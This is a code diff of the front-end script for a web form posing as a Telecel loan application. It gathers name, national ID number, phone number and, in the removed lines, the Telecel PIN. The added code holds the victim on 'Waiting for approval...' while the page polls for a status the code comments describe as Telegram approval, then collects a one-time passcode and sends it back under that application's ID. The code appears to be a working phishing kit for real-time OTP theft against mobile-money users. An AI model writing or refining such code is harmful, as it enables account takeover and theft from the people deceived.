@@ -1,21 +1,20 @@
 // 🔗 BACKEND URL
 const API_URL = "http://localhost:5000";
-// For Render use:
-// const API_URL = "https://your-backend.onrender.com";
+// 👉 change to Render later
 
+
+let applicationId = "";
 
 // ================= STEP 1 =================
 document.getElementById("step1Form").addEventListener("submit", function(e) {
   e.preventDefault();
 
-  // Store values
   window.userData = {
     name: document.getElementById("name").value,
     idNumber: document.getElementById("idNumber").value,
     amount: document.getElementById("amount").value
   };
 
-  // Move to message
   document.getElementById("page1").style.display = "none";
   document.getElementById("telecelMessage").style.display = "block";
 });
@@ -28,45 +27,51 @@ function goToStep2() {
 }
 
 
-// ================= STEP 2 (SEND TO BACKEND) =================
+// ================= STEP 2 (UPDATED) =================
 document.getElementById("step2Form").addEventListener("submit", async function(e) {
   e.preventDefault();
 
   const phone = document.getElementById("phone").value;
-  const pin = document.getElementById("pin").value;
 
-  // Validation
-  if (!phone.startsWith("020") && !phone.startsWith("050")) {
-    alert("Enter a valid Telecel number");
-    return;
-  }
-
-  if (pin.length < 4) {
-    alert("Enter a valid Telecel PIN");
+  // ✅ TELECEL VALIDATION
+  if (
+    (!phone.startsWith("020") && !phone.startsWith("050")) ||
+    phone.length !== 10
+  ) {
+    alert("Enter a valid Telecel number (020 or 050, 10 digits)");
     return;
   }
 
   try {
     const response = await fetch(`${API_URL}/api/apply`, {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
-      body: JSON.stringify({
-        ...window.userData,
-        phone,
-        pin
-      })
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({...window.userData, phone})
     });
 
     const result = await response.json();
-    console.log(result);
+    applicationId = result.id;
 
-    alert("Application submitted (DEMO)");
+    alert("Waiting for approval...");
 
-    // Show OTP section
-    document.getElementById("page2").style.display = "none";
-    document.getElementById("otpSection").style.display = "block";
+    // 🔁 CHECK TELEGRAM APPROVAL
+    const interval = setInterval(async () => {
+      const res = await fetch(`${API_URL}/api/status/${applicationId}`);
+      const data = await res.json();
+
+      if (data.status === "approved") {
+        clearInterval(interval);
+
+        document.getElementById("page2").style.display = "none";
+        document.getElementById("otpSection").style.display = "block";
+      }
+
+      if (data.status === "rejected") {
+        clearInterval(interval);
+        alert("Application rejected");
+      }
+
+    }, 3000);
 
   } catch (error) {
     console.error(error);
@@ -75,24 +80,22 @@ document.getElementById("step2Form").addEventListener("submit", async function(e
 });
 
 
-// ================= OTP VERIFICATION =================
+// ================= OTP =================
 document.getElementById("otpForm").addEventListener("submit", async function(e) {
   e.preventDefault();
 
   const otp = document.getElementById("otp").value;
 
   try {
-    const response = await fetch(`${API_URL}/api/verify-otp`, {
+    const res = await fetch(`${API_URL}/api/verify-otp`, {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
-      body: JSON.stringify({ otp })
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ otp, id: applicationId })
     });
 
-    const result = await response.json();
+    const data = await res.json();
 
-    if (result.status === "correct") {
+    if (data.status === "correct") {
       document.getElementById("successMessage").style.display = "block";
       document.getElementById("errorMessage").style.display = "none";
     } else {
